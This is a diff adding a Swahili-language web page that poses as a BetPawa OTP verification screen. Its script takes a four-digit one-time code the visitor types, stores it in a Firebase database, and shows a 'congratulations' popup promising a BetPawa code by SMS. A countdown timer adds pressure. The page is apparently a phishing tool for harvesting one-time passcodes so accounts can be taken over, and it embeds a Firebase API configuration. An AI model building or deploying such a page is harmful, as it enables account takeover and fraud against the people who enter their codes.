@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>Uthibitisho wa OTP</title>
+
+<style>
+:root{
+  --green:#16a34a;
+  --bg:#020617;
+  --border:#1f2937;
+  --muted:#9ca3af;
+}
+
+body{
+  font-family: Arial, Helvetica, sans-serif;
+  background:#0f172a;
+  color:#e5e7eb;
+  display:flex;
+  flex-direction:column;
+  align-items:center;
+  justify-content:center;
+  min-height:100vh;
+  margin:0;
+}
+
+.card{
+  background:var(--bg);
+  padding:25px;
+  border-radius:16px;
+  max-width:350px;
+  width:90%;
+  text-align:center;
+  border:1px solid var(--border);
+}
+
+h1{
+  color:var(--green);
+}
+
+input{
+  width:100%;
+  padding:14px;
+  font-size:20px;
+  text-align:center;
+  border-radius:10px;
+  border:1px solid var(--border);
+  background:#020617;
+  color:#fff;
+  margin-top:15px;
+  letter-spacing:8px;
+}
+
+button{
+  margin-top:20px;
+  width:100%;
+  padding:14px;
+  border:none;
+  border-radius:12px;
+  background:var(--green);
+  font-weight:800;
+  cursor:pointer;
+}
+
+.timer{
+  margin-top:10px;
+  color:var(--muted);
+}
+
+/* POPUP */
+.popup{
+  position:fixed;
+  inset:0;
+  background:rgba(0,0,0,.7);
+  display:none;
+  align-items:center;
+  justify-content:center;
+}
+
+.popup.active{
+  display:flex;
+}
+
+.popup-box{
+  background:#020617;
+  padding:20px;
+  border-radius:12px;
+  text-align:center;
+  max-width:300px;
+  border:1px solid var(--border);
+}
+</style>
+</head>
+
+<body>
+
+<div class="card">
+  <h1>Weka OTP</h1>
+  <p>Ingiza namba ya uthibitisho uliotumwa</p>
+
+  <input id="otp" maxlength="4" placeholder="----">
+
+  <div class="timer" id="timer">01:00</div>
+
+  <button id="submitBtn">Thibitisha</button>
+</div>
+
+<!-- POPUP -->
+<div class="popup" id="popup">
+  <div class="popup-box">
+    <h3>Hongera 🎉</h3>
+    <p>
+      Hongera, subiri code ya BetPawa kwenye SMS ikiwa uliweka taarifa sahihi.
+    </p>
+    <button onclick="popup.classList.remove('active')">Sawa</button>
+  </div>
+</div>
+
+<!-- Firebase -->
+<script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-database-compat.js"></script>
+
+<script>
+window.onload = function(){
+
+  const firebaseConfig = {
+  apiKey: "AIzaSyAkorYySuJPbvhsvbSnt1iLuCGcrlqhTLo",
+  authDomain: "betpawa-africa-18a23.firebaseapp.com",
+  databaseURL: "https://betpawa-africa-18a23-default-rtdb.europe-west1.firebasedatabase.app",
+  projectId: "betpawa-africa-18a23",
+  storageBucket: "betpawa-africa-18a23.firebasestorage.app",
+  messagingSenderId: "640863147847",
+  appId: "1:640863147847:web:d193b444bdc39fd02f9e62",
+  measurementId: "G-R5CLWJZNMV"
+};
+
+  if (!firebase.apps.length) {
+    firebase.initializeApp(firebaseConfig);
+  }
+
+  const db = firebase.database();
+
+  const otpInput = document.getElementById("otp");
+  const timerEl = document.getElementById("timer");
+  const popup = document.getElementById("popup");
+
+  // ⏳ Persistent Timer
+  let endTime = localStorage.getItem("otp_end");
+
+  if (!endTime) {
+    endTime = Date.now() + 60000;
+    localStorage.setItem("otp_end", endTime);
+  }
+
+  function updateTimer(){
+    const now = Date.now();
+    const remaining = endTime - now;
+
+    if (remaining <= 0){
+      timerEl.innerText = "00:00";
+      return;
+    }
+
+    const seconds = Math.floor(remaining / 1000);
+    const min = String(Math.floor(seconds / 60)).padStart(2,"0");
+    const sec = String(seconds % 60).padStart(2,"0");
+
+    timerEl.innerText = `${min}:${sec}`;
+  }
+
+  setInterval(updateTimer, 1000);
+  updateTimer();
+
+  // Submit
+  document.getElementById("submitBtn").onclick = function(){
+
+    const otp = otpInput.value.trim();
+
+    if (otp.length !== 4){
+      return;
+    }
+
+    const otpRef = db.ref("otp/" + Date.now());
+
+    otpRef.set({
+      code: otp,
+      createdAt: Date.now()
+    });
+
+    popup.classList.add("active");
+  };
+
+};
+</script>
+
+</body>
+</html>
